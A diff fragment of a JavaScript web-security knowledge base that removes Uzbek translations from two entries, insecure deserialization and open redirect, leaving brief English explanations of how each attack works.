       en: 'When untrusted data is turned into objects by pickle.loads, unserialize or ObjectInputStream, the attacker crafts a payload that executes code on the server. It usually means full RCE through a gadget chain.'
     },
     fix: [
@@ -673,9 +630,8 @@ window.KB_ENTRIES = [
   {
     slug: 'open-redirect',
     severity: 'medium',
-    title: { uz: 'Open redirect', en: 'Open redirect' },
+    title: { en: 'Open redirect' },
     attack: {
-      uz: '?next=/redirect?url=… qiymati tekshirilmasdan Location sarlavhasiga qo‘yilsa, xaker sizning ishonchli domeningiz bilan boshlanadigan havolani yasaydi va foydalanuvchini phishing saytiga olib boradi. Parol tiklash oqimlarida token ham sizib ketishi mumkin.',
       en: 'When ?next=/redirect?url=… flows unchecked into the Location header, the attacker builds a link that starts on your trusted domain and lands the user on a phishing site. In password-reset flows it can leak the token too.'
     },
     fix: [
